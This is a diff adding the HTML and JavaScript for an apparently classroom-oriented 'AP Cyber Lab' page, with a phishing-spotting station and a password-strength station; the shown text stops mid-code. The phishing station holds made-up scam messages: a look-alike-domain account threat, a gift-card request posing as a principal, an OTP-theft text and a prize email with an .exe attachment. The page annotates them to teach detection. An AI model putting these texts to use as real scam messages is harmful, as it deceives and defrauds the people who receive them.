@@ -1,0 +1,610 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>AP Cyber Lab</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Fredoka:wght@500;600;700&family=Nunito:wght@400;600;800&family=JetBrains+Mono:wght@400;700&display=swap" rel="stylesheet">
+<style>
+/* VOICE: playful classroom lab, loud and friendly, never messy; plain words first, vocab second
+   IDEA: the Graph Lab toy: thick black frames around red, blue and yellow blocks, one station per skill
+   PICTURE: the working station itself, big: an email to inspect, a firewall to fix, a hash that changes
+   COLOUR and TYPE: red/blue/yellow on white with black lines; Fredoka titles, Nunito body, JetBrains Mono for code and logs
+   LAYOUT: station tiles + stage left, mission panel right; stats and tip box below; stacks under 900px */
+:root{color-scheme:light dark;--bg:light-dark(#fffdf5,#121212);--panel:light-dark(#fff,#1c1c1c);--ink:light-dark(#111,#f4f4f4);--mute:light-dark(#555,#b8b8b8);--line:light-dark(#e7e3d6,#343434);--soft:light-dark(#f6f3ea,#252525);
+--r:light-dark(#e3241b,#ff4b3e);--b:light-dark(#1450d2,#5287ff);--y:#ffc81e;--k:light-dark(#111,#f2f2f2);--onk:light-dark(#fff,#111);--g:light-dark(#178a4c,#4cc98a)}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.5 Nunito,system-ui,sans-serif;overflow-x:clip}
+h1,h2,h3{font-family:Fredoka,Nunito,sans-serif;line-height:1.1;margin:0;text-wrap:balance}
+button,input,select,textarea{font:inherit;color:inherit}
+button{cursor:pointer}
+code,.mono{font-family:"JetBrains Mono",ui-monospace,monospace}
+:focus-visible{outline:3px solid var(--b);outline-offset:2px}
+.box{background:var(--panel);border:3px solid var(--k);border-radius:14px}
+[hidden]{display:none!important}
+@media (prefers-reduced-motion:reduce){*,*::before,*::after{animation:none!important;transition:none!important}}
+</style>
+</head>
+<body>
+
+<style>
+.stripe{display:grid;grid-template-columns:3fr 1fr 2fr 1fr 4fr;height:12px;border-bottom:3px solid var(--k)}
+.stripe i:nth-child(1){background:var(--r)}.stripe i:nth-child(2){background:var(--panel)}.stripe i:nth-child(3){background:var(--y)}.stripe i:nth-child(4){background:var(--k)}.stripe i:nth-child(5){background:var(--b)}
+header{padding:22px max(4vw,16px) 6px;max-width:1320px;margin:auto;display:flex;flex-wrap:wrap;gap:6px 20px;align-items:baseline}
+header h1{font-size:clamp(34px,5vw,50px);font-weight:700}
+header h1 span{display:inline-block;padding:0 .18em;border:3px solid var(--k);border-radius:10px;margin-left:.1em;background:var(--y);color:#111}
+header p{margin:0;color:var(--mute);max-width:62ch}
+</style>
+<div class="stripe" aria-hidden="true"><i></i><i></i><i></i><i></i><i></i></div>
+<header>
+  <h1>AP Cyber <span>Lab</span></h1>
+  <p>Pick a station. Each one lets you try a real cybersecurity skill from the AP course, see what happens, and fix it.</p>
+</header>
+
+<style>
+.lab{max-width:1320px;margin:auto;padding:12px max(4vw,16px) 40px;display:grid;grid-template-columns:minmax(0,1.65fr) minmax(0,1fr);grid-template-areas:'main side' 'info side';gap:0 20px;align-items:start}
+.lab>section{grid-area:main}.lab>aside{grid-area:side;grid-row:1/span 2}.lab>.info{grid-area:info}
+@media(max-width:900px){.lab{grid-template-columns:minmax(0,1fr);grid-template-areas:'main' 'side' 'info';row-gap:14px}.lab>aside{grid-row:auto}}
+@media(max-width:600px){.units{flex-wrap:nowrap!important;overflow-x:auto;padding-bottom:4px}.uc{flex:none}}
+.units{display:flex;flex-wrap:wrap;gap:6px;margin-bottom:10px}
+.uc{min-height:36px;padding:2px 12px;border:2px solid var(--k);border-radius:99px;background:var(--panel);font-weight:800;font-size:13px}
+.uc[aria-pressed=true]{background:var(--k);color:var(--onk)}
+.types{display:grid;grid-template-columns:repeat(auto-fill,minmax(86px,1fr));gap:8px;margin-bottom:12px}
+.tb{position:relative;border:3px solid var(--k);border-radius:12px;background:var(--panel);padding:10px 4px 6px;min-height:76px;display:flex;flex-direction:column;align-items:center;gap:2px;font-weight:800;font-size:13px;transition:transform .12s;text-align:center;line-height:1.15}
+.tb svg{width:32px;height:28px}
+.tb:hover{transform:translateY(-2px)}
+.tb[aria-pressed=true]{background:var(--b);color:#fff}
+.tb[aria-pressed=true] .ik{stroke:#fff}
+.tb .un{position:absolute;top:-9px;left:-6px;border:2px solid var(--k);border-radius:99px;font-size:11px;padding:0 6px;line-height:16px;color:#111}
+.tb .ok{position:absolute;top:-9px;right:-6px;background:var(--g);color:#fff;border:2px solid var(--k);border-radius:99px;font-size:11px;padding:0 6px;line-height:16px}
+.ik{stroke:var(--k);stroke-width:2.5;fill:none;stroke-linejoin:round;stroke-linecap:round}
+.stage{padding:clamp(14px,2.4vw,24px);min-height:420px}
+.stage h2{font-size:clamp(24px,3vw,32px);margin-bottom:4px}
+.lead{margin:0 0 14px;color:var(--mute)}
+</style>
+<main class="lab">
+<section aria-label="Station">
+  <div class="units" id="units" role="group" aria-label="Filter by unit"></div>
+  <div class="types" id="tiles" role="group" aria-label="Stations"></div>
+  <div class="box stage" id="stage"></div>
+
+<style>
+.stats{display:grid;grid-template-columns:repeat(4,minmax(0,1fr));gap:8px;margin-top:14px}
+@media(max-width:700px){.stats{grid-template-columns:repeat(2,minmax(0,1fr))}}
+.st{border:3px solid var(--k);border-radius:12px;padding:8px 10px;background:var(--panel)}
+.st small{display:block;font-weight:800;color:var(--mute);font-size:13px}
+.st strong{font:600 clamp(18px,2.2vw,24px) Fredoka,sans-serif}
+.st em{display:block;font-style:normal;font-size:13px;color:var(--mute)}
+.st:nth-child(4n+1){border-top:10px solid var(--r)}.st:nth-child(4n+2){border-top:10px solid var(--b)}.st:nth-child(4n+3){border-top:10px solid var(--y)}.st:nth-child(4n){border-top:10px solid var(--k)}
+.tip{margin-top:14px;padding:16px 18px;display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:8px 24px}
+@media(max-width:700px){.tip{grid-template-columns:minmax(0,1fr)}}
+.tip h2{font-size:24px;grid-column:1/-1}
+.tip p{margin:0}.tip .lb{font-weight:800}
+.words{grid-column:1/-1;display:grid;grid-template-columns:repeat(auto-fill,minmax(220px,1fr));gap:6px 16px;margin-top:4px}
+.words div{font-size:15px}.words b{display:inline}
+</style>
+</section>
+<aside class="box panel" id="panel" aria-label="Mission"></aside>
+<div class="info">
+  <div class="stats" id="stats"></div>
+  <div class="box tip" id="tip"></div>
+</div>
+
+<style>
+.panel{padding:16px}
+.panel h2{font-size:24px;margin-bottom:8px}
+.panel p{margin:0 0 10px}
+.mission{background:var(--soft);border-radius:12px;padding:12px 14px;margin-bottom:12px;border-left:8px solid var(--y)}
+.mission b{display:block;font-family:Fredoka,sans-serif;font-size:18px;margin-bottom:2px}
+.prog{height:14px;border:2px solid var(--k);border-radius:99px;overflow:hidden;background:var(--soft);margin:6px 0 12px}
+.prog i{display:block;height:100%;background:var(--g);transition:width .3s}
+.btns{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:8px;margin-top:10px}
+.btn{min-height:44px;padding:6px 12px;border:3px solid var(--k);border-radius:12px;background:var(--panel);font-weight:800}
+.btn.r{background:var(--r);color:#fff}.btn.b{background:var(--b);color:#fff}.btn.y{background:var(--y);color:#111}.btn.g{background:var(--g);color:#fff}
+.btn:disabled{opacity:.45;cursor:default}
+.btn:active{transform:translateY(1px)}
+.fb{border-radius:10px;padding:10px 12px;margin-top:10px;font-weight:600;border:2px solid var(--k)}
+.fb.good{background:color-mix(in srgb,var(--g) 18%,var(--panel))}.fb.bad{background:color-mix(in srgb,var(--r) 14%,var(--panel))}.fb.info{background:color-mix(in srgb,var(--y) 30%,var(--panel))}
+.chips{display:flex;flex-wrap:wrap;gap:6px}
+.chip{border:2px solid var(--k);border-radius:99px;padding:2px 10px;font-size:13px;font-weight:800;background:var(--panel)}
+.chip.on{background:var(--y);color:#111}.chip.off{opacity:.45}
+.fld{display:block;font-weight:800;font-size:14px;margin-bottom:10px}
+.fld input,.fld select,.fld textarea{display:block;width:100%;margin-top:4px;min-height:44px;font-size:16px;padding:6px 10px;border:2px solid var(--k);border-radius:10px;background:var(--bg)}
+.chk{display:flex;align-items:center;gap:10px;font-weight:800;min-height:44px;cursor:pointer}
+.chk input{width:22px;height:22px;accent-color:var(--b)}
+.small{font-size:13px;color:var(--mute)}
+</style>
+</main>
+
+<style>
+/* station pieces */
+.mail{border:3px solid var(--k);border-radius:12px;background:var(--panel);overflow:hidden}
+.mail .hd{background:var(--soft);padding:10px 14px;border-bottom:2px solid var(--line);font-size:15px}
+.mail .hd div{margin:2px 0}
+.mail .bd{padding:14px;font-size:17px;line-height:1.7}
+.hs{border-radius:4px;cursor:pointer;padding:1px 2px;transition:background .15s}
+.hs:hover{background:color-mix(in srgb,var(--y) 40%,transparent)}
+.hs.found{background:var(--y);color:#111;box-shadow:0 0 0 2px var(--k)}
+.hs.miss{text-decoration:line-through wavy var(--mute)}
+.lnk{color:var(--b);text-decoration:underline}
+.sms{max-width:420px;margin:auto;background:var(--soft);border:3px solid var(--k);border-radius:22px;padding:16px}
+.bubble{background:var(--panel);border:2px solid var(--k);border-radius:16px 16px 16px 4px;padding:10px 14px;font-size:17px;line-height:1.6}
+.meter{height:22px;border:3px solid var(--k);border-radius:99px;overflow:hidden;background:var(--soft)}
+.meter i{display:block;height:100%;transition:width .25s,background .25s}
+.pw{display:flex;gap:8px}.pw input{flex:1;min-height:52px;font-size:20px;padding:6px 12px;border:3px solid var(--k);border-radius:12px;background:var(--bg);font-family:"JetBrains Mono",monospace}
+.big{font:700 clamp(26px,4vw,40px) Fredoka,sans-serif;line-height:1.1}
+.grid3{display:grid;grid-template-columns:auto repeat(3,minmax(0,1fr));gap:6px;align-items:stretch;max-width:520px}
+.grid3 .ax{font-size:13px;font-weight:800;color:var(--mute);display:flex;align-items:center;justify-content:center;text-align:center}
+.cell{min-height:64px;border:3px solid var(--k);border-radius:10px;font-weight:800;font-size:15px}
+.cell.L{background:color-mix(in srgb,var(--g) 30%,var(--panel))}.cell.M{background:color-mix(in srgb,var(--y) 55%,var(--panel))}.cell.H{background:color-mix(in srgb,var(--r) 40%,var(--panel))}
+.cell.pick{outline:4px solid var(--b);outline-offset:2px}
+.case{border:3px dashed var(--k);border-radius:12px;padding:14px;font-size:18px;margin-bottom:14px;background:var(--soft)}
+.lanes{width:100%;min-width:640px;height:auto;display:block}
+.ctrl{display:grid;grid-template-columns:minmax(0,1fr) auto;align-items:center;gap:8px;padding:6px 0;border-top:1px solid var(--line)}
+.ctrl small{display:block;color:var(--mute);font-size:12px}
+.cost{font-weight:800;font-size:13px;border:2px solid var(--k);border-radius:99px;padding:0 8px;white-space:nowrap}
+.acl{width:100%;border-collapse:collapse;font-size:15px}
+.acl.wide{min-width:600px}
+.acl th{font-size:12px;text-align:left;color:var(--mute);padding:4px}
+.acl td{padding:4px;border-top:1px solid var(--line);vertical-align:middle}
+.acl select,.acl input{min-height:40px;font-size:15px;padding:4px 6px;border:2px solid var(--k);border-radius:8px;background:var(--bg);width:100%}
+.acl .act{min-width:78px;min-height:40px;border:2px solid var(--k);border-radius:8px;font-weight:800}
+.acl .act.A{background:var(--g);color:#fff}.acl .act.D{background:var(--r);color:#fff}
+.acl .mini{width:36px;height:36px;border:2px solid var(--k);border-radius:8px;background:var(--panel);font-weight:800}
+.acl tr.hit td{background:color-mix(in srgb,var(--y) 35%,transparent)}
+.pk{display:grid;grid-template-columns:minmax(0,1fr) auto;gap:4px 10px;align-items:center;padding:8px 10px;border:2px solid var(--k);border-radius:10px;margin-bottom:6px;cursor:pointer;background:var(--panel)}
+.pk.sel{outline:3px solid var(--b)}
+.pk small{display:block;color:var(--mute);font-size:12px}
+.badge{font-weight:800;font-size:13px;border-radius:99px;padding:2px 10px;border:2px solid var(--k);white-space:nowrap}
+.badge.A{background:var(--g);color:#fff}.badge.D{background:var(--r);color:#fff}
+.hash{font-family:"JetBrains Mono",monospace;font-size:14px;word-break:break-all;background:var(--soft);border:2px solid var(--k);border-radius:10px;padding:8px 10px;line-height:1.6}
+.hash .d{background:var(--r);color:#fff;border-radius:2px}
+.ta{width:100%;min-height:70px;font-size:16px;padding:8px 10px;border:2px solid var(--k);border-radius:10px;background:var(--bg);font-family:"JetBrains Mono",monospace;resize:vertical}
+.two2{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:14px}
+@media(max-width:640px){.two2{grid-template-columns:minmax(0,1fr)}}
+.ls{font-family:"JetBrains Mono",monospace;font-size:clamp(15px,2.4vw,20px);background:#111;color:#eee;border-radius:12px;padding:14px;overflow-x:auto;white-space:nowrap;border:3px solid var(--k)}
+.ls .o{color:#ff8a80}.ls .gp{color:#8ab4ff}.ls .ot{color:#ffd54f}
+.perm{display:grid;grid-template-columns:auto repeat(3,minmax(0,1fr));gap:6px;max-width:460px;margin:14px 0}
+.perm .h{font-weight:800;font-size:13px;color:var(--mute);text-align:center}
+.perm .who{font-weight:800;display:flex;align-items:center}
+.pb{min-height:52px;border:3px solid var(--k);border-radius:10px;background:var(--soft);font:700 18px "JetBrains Mono",monospace}
+.pb.on{color:#fff}.pb.on.o{background:var(--r)}.pb.on.gp{background:var(--b)}.pb.on.ot{background:#111;color:var(--y)}
+.term{display:flex;gap:6px;align-items:center;background:#111;color:#eee;border-radius:12px;padding:8px 12px;border:3px solid var(--k)}
+.term span{font-family:"JetBrains Mono",monospace;color:var(--y)}
+.term input{flex:1;background:transparent;border:0;color:#fff;font:16px "JetBrains Mono",monospace;min-height:40px;outline:none}
+.tabs{display:flex;gap:6px;margin-bottom:12px;flex-wrap:wrap}
+.tab{min-height:40px;padding:4px 14px;border:3px solid var(--k);border-radius:10px;background:var(--panel);font-weight:800}
+.tab[aria-selected=true]{background:var(--y);color:#111}
+.form{display:grid;gap:8px;max-width:440px}
+.form input{min-height:46px;font-size:16px;padding:6px 10px;border:2px solid var(--k);border-radius:10px;background:var(--bg);font-family:"JetBrains Mono",monospace}
+.code{font-family:"JetBrains Mono",monospace;font-size:15px;background:#111;color:#e8e8e8;border-radius:12px;padding:12px 14px;border:3px solid var(--k);overflow-x:auto;white-space:pre-wrap;word-break:break-word;line-height:1.6}
+.code .u{background:#1450d2;color:#fff;border-radius:3px;padding:0 2px}.code .x{background:#e3241b;color:#fff;border-radius:3px;padding:0 2px}
+.log{font-family:"JetBrains Mono",monospace;font-size:13.5px;border:3px solid var(--k);border-radius:12px;overflow:hidden}
+.log button{display:block;width:100%;text-align:left;border:0;border-bottom:1px solid var(--line);background:var(--panel);padding:7px 10px;font:inherit;line-height:1.45;white-space:pre-wrap;word-break:break-word}
+.log button:last-child{border-bottom:0}
+.log button:hover{background:var(--soft)}
+.log button.mark{background:color-mix(in srgb,var(--y) 55%,var(--panel));box-shadow:inset 6px 0 0 var(--k)}
+.log button.right{background:color-mix(in srgb,var(--g) 30%,var(--panel))}
+.log button.wrong{background:color-mix(in srgb,var(--r) 22%,var(--panel))}
+.opts{display:grid;grid-template-columns:minmax(0,1fr);gap:6px}
+.opt{min-height:44px;border:3px solid var(--k);border-radius:10px;background:var(--panel);font-weight:800;text-align:left;padding:6px 12px}
+.opt.sel{background:var(--b);color:#fff}.opt.yes{background:var(--g);color:#fff}.opt.no{background:var(--r);color:#fff}
+.key{display:grid;grid-template-columns:minmax(0,1fr) minmax(0,1fr);gap:10px}
+</style>
+
+<script>
+{
+/* ---------- helpers ---------- */
+const $=id=>document.getElementById(id);
+const esc=s=>String(s).replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+const store={get(k,d){try{const v=localStorage.getItem('cyberlab-'+k);return v?JSON.parse(v):d}catch(e){return d}},set(k,v){try{localStorage.setItem('cyberlab-'+k,JSON.stringify(v))}catch(e){}}};
+const done=store.get('done',{});
+const UCOL=['','var(--r)','var(--b)','var(--y)','#9aa0a6','#ff9b91'];
+const UNAME=['All','Intro to Security','Securing Spaces','Securing Networks','Securing Devices','Apps and Data'];
+let unit=0,cur=null,S={};
+const stage=$('stage'),panel=$('panel');
+function finish(id){if(!done[id]){done[id]=1;store.set('done',done);tiles();stats()}}
+
+/* ---------- SHA-256 (real, built in so it works anywhere) ---------- */
+const PR=[];for(let n=2;PR.length<64;n++){if(PR.every(p=>n%p))PR.push(n)}
+const frac=x=>Math.floor((x-Math.floor(x))*2**32)>>>0;
+const HK=PR.slice(0,8).map(p=>frac(Math.sqrt(p))),KK=PR.map(p=>frac(Math.cbrt(p)));
+const ror=(x,n)=>(x>>>n)|(x<<(32-n));
+function sha256(s){
+  const b=new TextEncoder().encode(s),l=b.length,n=((l+9+63)>>6)<<6,m=new Uint8Array(n);m.set(b);m[l]=0x80;
+  const dv=new DataView(m.buffer),bits=l*8;dv.setUint32(n-4,bits>>>0);dv.setUint32(n-8,Math.floor(bits/2**32));
+  let h=HK.slice();const w=new Uint32Array(64);
+  for(let o=0;o<n;o+=64){
+    for(let i=0;i<16;i++)w[i]=dv.getUint32(o+i*4);
+    for(let i=16;i<64;i++){const a=w[i-15],c=w[i-2];w[i]=(w[i-16]+(ror(a,7)^ror(a,18)^(a>>>3))+w[i-7]+(ror(c,17)^ror(c,19)^(c>>>10)))>>>0}
+    let[a,bb,c,d,e,f,g,hh]=h;
+    for(let i=0;i<64;i++){const t1=(hh+(ror(e,6)^ror(e,11)^ror(e,25))+((e&f)^(~e&g))+KK[i]+w[i])>>>0,t2=((ror(a,2)^ror(a,13)^ror(a,22))+((a&bb)^(a&c)^(bb&c)))>>>0;hh=g;g=f;f=e;e=(d+t1)>>>0;d=c;c=bb;bb=a;a=(t1+t2)>>>0}
+    h=[a,bb,c,d,e,f,g,hh].map((x,i)=>(x+h[i])>>>0);
+  }
+  return h.map(x=>x.toString(16).padStart(8,'0')).join('');
+}
+
+/* ======================================================================
+   STATIONS
+   ====================================================================== */
+const ST=[];
+
+/* ---------- 1. Phish Finder (Unit 1.1, 2.1.A) ---------- */
+const MSGS=[
+{kind:'mail',from:'BoxDrive Security <do-not-reply@b0xdrive-support.com>',to:'you@school.edu',subj:'[URGENT] Your account will be deleted in 1 hour',
+ parts:[['Hi student,'],['\n\nWe noticed unusual activity on your account. '],['If you do not verify within 1 hour',1],[', '],['all of your files will be permanently deleted.',2],['\n\n'],['Over 9,000 students have already verified today.',3],['\n\n'],['Verify my account now',4,'lnk'],['\n\nThank you,\nThe BoxDrive Security Team']],
+ flags:['Sender address: "b0xdrive" uses a zero instead of the letter o. Fake look-alike domain.','Urgency: a tight deadline (1 hour) so you act before you think.','Intimidation: a scary consequence (lose all files) to make you afraid.','Consensus: "everyone else already did it" social pressure.','Link: hover it and the real address is boxdrive.verify-login.co, not the real site. Credential harvesting.'],
+ tags:['Look-alike sender','Urgency','Intimidation','Consensus','Bad link']},
+{kind:'mail',from:'Principal Davis <principal.davis@mail-schoolstaff.net>',to:'you@school.edu',subj:'Quick favor',
+ parts:[['Hi,'],['\n\n'],['I\'m in a meeting and can\'t talk on the phone.',0],[' '],['I need you to buy five $50 gift cards for staff appreciation',1],[' '],['before 3:00 today.',2],['\n\n'],['Scratch off the back and email me the codes.',3],[' '],['Please keep this a surprise and don\'t tell anyone.',4],['\n\nThanks,\nPrincipal Davis']],
+ flags:['Pretexting: a believable story (busy in a meeting) that also stops you from calling to check.','Authority: pretends to be your boss so you feel you must obey.','Urgency: a same-day deadline.','Elicitation: asks you to send secret codes. Gift card codes are as good as cash.','Secrecy: "don\'t tell anyone" keeps you from asking someone who would spot the scam.'],
+ tags:['Pretexting','Authority','Urgency','Asks for secrets','Secrecy']},
+{kind:'sms',from:'+1 (555) 013-8842',
+ parts:[['Hey!! '],['It\'s Jordan from your class',0],[', '],['I lost my phone so this is my new number.',1],[' '],['A 6 digit code just got texted to you by mistake, can you send it to me?',2],[' '],['Hurry, it expires in 2 min',3],[' lol']],
+ flags:['Familiarity: pretends to be someone you know so you trust them.','New number: you can\'t tell it\'s really Jordan. Check another way first.','One-time code: that code logs someone into YOUR account. Never share a one-time password (OTP).','Urgency: a countdown so you don\'t stop to think.'],
+ tags:['Familiarity','Unknown number','Wants your code','Urgency']},
+{kind:'mail',from:'Concert Rewards <winners@freetix-now.biz>',to:'you@school.edu',subj:'You were selected!',
+ parts:[['Congratulations! You were randomly selected for 2 free concert tickets. '],['Only 3 pairs are left',0],[' and they go to whoever claims first.\n\n'],['Just confirm your name, home address, and date of birth',1],[' '],['and open the attached file to print your tickets:',2],['\n\n'],['Tickets_Print.exe',3,'lnk'],['\n\nEnjoy the show!']],
+ flags:['Scarcity: "only 3 left" makes you rush.','Personal info: name, address, and birthday can be used to impersonate you or answer security questions.','Attachment: real tickets are never a program you must run.','.exe file: a program, not a ticket. Opening it could install malware.'],
+ tags:['Scarcity','Asks for personal info','Strange attachment','.exe file']}
+];
+ST.push({id:'phish',unit:1,name:'Phish Finder',skill:'Analyze Risk',topics:'1.1, 2.1.A',
+ ic:'<path class="ik" d="M3 8h28v18H3zM3 8l14 10L31 8"/>',
+ init(){S={i:0,found:new Set(),total:0,score:0}},
+ stage(){const m=MSGS[S.i];const body=m.parts.map((p,k)=>{const t=esc(p[0]).replace(/\n/g,'<br>');if(p[1]==null)return `<span class="hs" data-n="${k}">${t}</span>`;return `<span class="hs ${p[2]||''}${S.found.has(p[1])?' found':''}" data-f="${p[1]}">${t}</span>`}).join('');
+  const fromHs=m.kind==='mail'?`<span class="hs${m.flags[0].startsWith('Sender')&&S.found.has(0)?' found':''}" data-from="1">${esc(m.from)}</span>`:'';
+  return `<h2>Phish Finder</h2><p class="lead">Message ${S.i+1} of ${MSGS.length}. Click every part that looks like a trick. Click normal parts and you'll be told they're fine.</p>`+
+  (m.kind==='mail'?`<div class="mail"><div class="hd"><div><b>From:</b> ${fromHs}</div><div><b>To:</b> ${esc(m.to)}</div><div><b>Subject:</b> ${esc(m.subj)}</div></div><div class="bd">${body}</div></div>`:
+  `<div class="sms"><div class="small" style="text-align:center;margin-bottom:8px">Text message from ${esc(m.from)}</div><div class="bubble">${body}</div></div>`)+`<div id="pfb"></div>`},
+ panel(){const m=MSGS[S.i],n=m.flags.length+(m.kind==='mail'&&m.from.includes('b0x')?0:0),got=S.found.size;
+  return `<h2>Your mission</h2><div class="mission"><b>Spot the social engineering</b>Find all ${m.flags.length} red flags in this message.</div><div class="prog"><i style="width:${got/m.flags.length*100}%"></i></div><p><b>${got} of ${m.flags.length}</b> red flags found</p><div class="chips">${m.tags.map((t,i)=>`<span class="chip ${S.found.has(i)?'on':'off'}">${t}</span>`).join('')}</div>
+  <div class="btns"><button class="btn" id="pprev" ${S.i?'':'disabled'}>Back</button><button class="btn b" id="pnext">${S.i<MSGS.length-1?'Next message':'Start over'}</button></div>
+  <p class="small" style="margin-top:12px">All messages are made up for practice.</p>`},
+ bind(){stage.querySelectorAll('.hs').forEach(el=>el.onclick=()=>{const m=MSGS[S.i];let k=el.dataset.f;
+   if(el.dataset.from)k=0;
+   const fb=$('pfb');
+   if(el.dataset.from&&!m.flags[0].startsWith('Sender')){fb.innerHTML=`<div class="fb info">The sender name is part of it. Look closely at the address after the name: ${esc(m.from.split('<')[1]||'').replace('>','')}. Does it match the real organization?</div>`;return}
+   if(k==null){fb.innerHTML='<div class="fb info">That part looks normal. Keep looking.</div>';return}
+   k=+k;S.found.add(k);fb.innerHTML=`<div class="fb good"><b>${MSGS[S.i].tags[k]}.</b> ${MSGS[S.i].flags[k]}</div>`;
+   if(S.found.size===m.flags.length){fb.innerHTML+=`<div class="fb good">All red flags found! ${S.i===MSGS.length-1?'You finished every message.':'Go to the next message.'}</div>`;if(S.i===MSGS.length-1)finish('phish')}
+   stage.querySelectorAll('[data-f="'+k+'"]').forEach(x=>x.classList.add('found'));if(el.dataset.from)el.classList.add('found');panel.innerHTML=this.panel();this.bindPanel()});
+  this.bindPanel()},
+ bindPanel(){$('pnext').onclick=()=>{S.i=(S.i+1)%MSGS.length;S.found=new Set();show()};$('pprev').onclick=()=>{S.i--;S.found=new Set();show()}},
+ tip:{what:'Social engineering is tricking a person instead of hacking a computer. The message pushes your feelings (fear, rush, trust) so you click, download, or share something.',ask:'Who really sent this? What do they want me to do? Why the rush? Can I check another way, like calling the real person?',exam:'Questions name a tactic and ask you to match it: urgency (deadline), intimidation (threat), authority (boss), consensus (everyone did it), scarcity (only a few left), familiarity (pretends to know you), pretexting (fake reason to contact you).',
+  words:[['Phishing','a fake message that tries to get you to click, download, or share.'],['Elicitation','getting a person to reveal secret info.'],['OTP','one-time password; a code that proves it is you.'],['Credential harvesting','a fake login page that steals what you type.']]}
+});
+
+/* ---------- 2. Password Lab (Unit 1.2, 4.2) ---------- */
+const COMMON=['password','qwerty','letmein','welcome','dragon','football','monkey','iloveyou','admin','sunshine','princess','abc123','123456','baseball','shadow','master','summer','winter','fluffy','buster'];
+ST.push({id:'pass',unit:1,name:'Password Lab',skill:'Mitigate Risk',topics:'1.2, 4.2.B–D',
+ ic:'<g class="ik"><rect x="6" y="13" width="22" height="13" rx="2"/><path d="M11 13V9a6 6 0 0112 0v4"/></g>',
+ init(){S={pw:'',mfa:false,show:false}},
+ analyze(pw){const sets={lower:/[a-z]/.test(pw),upper:/[A-Z]/.test(pw),digit:/\d/.test(pw),sym:/[^A-Za-z0-9]/.test(pw)};
+  const pool=(sets.lower?26:0)+(sets.upper?26:0)+(sets.digit?10:0)+(sets.sym?33:0);let bits=pw.length?pw.length*Math.log2(Math.max(pool,1)):0;
+  const low=pw.toLowerCase(),warns=[];const word=COMMON.find(w=>low.includes(w));
+  if(word){warns.push(`Has a very common word ("${word}"). Attack tools try those first.`);bits=Math.min(bits,Math.log2(1e6)+ (pw.length-word.length)*3)}
+  if(/^[A-Za-z]+\d{2,4}[^A-Za-z0-9]?$/.test(pw)&&pw.length<14){warns.push('Follows the most common pattern: word + numbers + symbol at the end.');bits=Math.min(bits,36)}
+  if(/(19|20)\d\d/.test(pw))warns.push('Has a year in it. Birthdays and years are easy to guess.');
+  if(/(.)\1\1/.test(pw))warns.push('Repeats the same character 3+ times.');
+  if(pw.length&&pw.length<12)warns.push('Shorter than 12 characters. Length matters most.');
+  return{sets,pool,bits,warns}},
+ crack(bits){if(bits<=0)return'—';const s=2**(bits-1)/1e10;if(s<1)return'instantly';if(s>3.15e16)return'longer than a billion years';
+  const t=[[1,'second'],[60,'minute'],[3600,'hour'],[86400,'day'],[31536000,'year'],[3.15e10,'thousand years'],[3.15e13,'million years']];let best=t[0];for(const x of t)if(s>=x[0])best=x;
+  const n=Math.round(s/best[0]);return `about ${n.toLocaleString()} ${best[1]}${n===1||best[1].endsWith('years')?'':'s'}`},
+ stage(){return `<h2>Password Lab</h2><p class="lead">Type a practice password (never a real one!) and watch how hard it is to crack.</p>
+  <div class="pw"><input id="pwin" type="${S.show?'text':'password'}" value="${esc(S.pw)}" placeholder="Try a password" autocomplete="off" spellcheck="false" aria-label="Practice password"><button class="btn" id="pwshow">${S.show?'Hide':'Show'}</button></div>
+  <div style="margin:16px 0 6px" class="small">Strength</div><div class="meter"><i id="pwbar"></i></div>
+  <div style="margin-top:14px" class="two2"><div><div class="small">Time for a fast computer to crack it (offline, 10 billion guesses a second)</div><div class="big" id="pwtime">—</div></div><div><div class="small">Character sets used</div><div class="chips" id="pwsets" style="margin-top:6px"></div><div class="small" style="margin-top:8px" id="pwlen"></div></div></div>
+  <div id="pwwarn"></div><div id="pwmfa"></div>`},
+ panel(){return `<h2>Your mission</h2><div class="mission"><b>Build a strong password</b>Get the meter to <b style="display:inline;font-size:inherit">Strong</b> with no warnings. Then turn on MFA.</div>
+  <p class="small">Try these examples:</p><div class="opts">${['Fluffy2009!','password123','Summer24$','correct-horse-battery-staple','Tr7$kq!9Zp2&mW'].map(p=>`<button class="opt mono" data-pw="${esc(p)}">${esc(p)}</button>`).join('')}</div>
+  <label class="chk" style="margin-top:10px"><input type="checkbox" id="mfa" ${S.mfa?'checked':''}> Turn on multifactor authentication (MFA)</label>
+  <p class="small">Account lockout: most systems lock you out after 3–5 wrong tries. That stops online guessing, but not offline attacks on a stolen password file.</p>`},
+ update(){const a=this.analyze(S.pw),pct=Math.min(100,a.bits/80*100),strong=a.bits>=60&&!a.warns.length;
+  const lvl=!S.pw?'':a.bits<28?'Very weak':a.bits<40?'Weak':a.bits<60||a.warns.length?'Okay':'Strong';
+  $('pwbar').style.width=pct+'%';$('pwbar').style.background=a.bits<40?'var(--r)':a.bits<60||a.warns.length?'var(--y)':'var(--g)';
+  $('pwtime').textContent=S.pw?this.crack(a.bits)+(lvl?' · '+lvl:''):'—';
+  $('pwsets').innerHTML=[['lower','a–z'],['upper','A–Z'],['digit','0–9'],['sym','!@#$']].map(([k,l])=>`<span class="chip ${a.sets[k]?'on':'off'}">${l}</span>`).join('');
+  $('pwlen').textContent=`${S.pw.length} characters · ${a.pool} possible characters each · about ${Math.round(a.bits)} bits`;
+  $('pwwarn').innerHTML=a.warns.map(w=>`<div class="fb bad">${esc(w)}</div>`).join('')+(strong?'<div class="fb good">Strong! Long, random, and no patterns.</div>':'');
+  $('pwmfa').innerHTML=S.mfa?'<div class="fb good"><b>MFA is on.</b> Even if someone steals or guesses this password, they still need your second factor (like a code on your phone) to get in.</div>':'';
+  if(strong&&S.mfa)finish('pass')},
+ bind(){const i=$('pwin');i.oninput=()=>{S.pw=i.value;this.update()};$('pwshow').onclick=()=>{S.show=!S.show;i.type=S.show?'text':'password';$('pwshow').textContent=S.show?'Hide':'Show'};
